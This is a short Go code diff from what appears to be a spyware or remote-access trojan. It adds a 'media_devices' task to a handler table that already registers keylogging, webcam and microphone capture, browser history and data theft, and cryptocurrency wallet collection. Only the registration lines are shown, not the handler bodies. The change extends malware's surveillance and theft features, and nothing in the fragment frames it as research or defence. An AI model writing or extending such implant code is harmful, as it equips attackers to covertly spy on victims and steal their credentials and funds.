@@ -16,6 +16,7 @@ func init() {
 	taskHandlers["keylogger_dump"] = handleKeyloggerDump
 	taskHandlers["webcam"] = handleWebcam
 	taskHandlers["mic"] = handleMic
+	taskHandlers["media_devices"] = handleMediaDevices
 	taskHandlers["browser_history"] = handleBrowserHistory
 	taskHandlers["browser_steal"] = handleBrowserSteal
 	taskHandlers["wallet_collect"] = handleWalletCollect
